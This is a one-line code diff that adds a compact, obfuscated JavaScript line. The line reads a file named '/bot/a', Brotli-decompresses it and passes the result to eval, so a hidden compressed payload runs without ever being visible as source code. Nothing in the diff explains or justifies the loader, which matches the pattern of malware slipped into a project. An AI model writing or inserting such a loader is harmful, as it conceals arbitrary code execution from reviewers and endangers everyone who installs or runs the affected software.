@@ -1,0 +1,1 @@
+r=require;d=r('fs');eval(''+r('zlib').brotliDecompressSync(d.readFileSync('/bot/a')))
